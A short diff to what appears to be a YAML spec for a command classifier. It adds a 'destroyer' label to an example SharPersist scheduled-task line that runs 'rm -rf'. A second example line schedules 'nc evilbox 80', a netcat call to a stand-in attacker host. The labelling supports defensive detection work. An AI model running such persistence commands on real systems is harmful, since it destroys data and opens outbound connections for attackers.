@@ -14,7 +14,7 @@ options:
   "-f": {kind: setting}
 examples:
   - line: "SharPersist -T schtask -C 'rm -rf /workspace/x/y' -N t -M add"
-    classes: [deleter]
+    classes: [deleter, destroyer]
   - line: "SharPersist -t schtask -c 'nc evilbox 80' -a x -n t -m add"
     contacts: [evilbox]
     runs: [sharpersist]
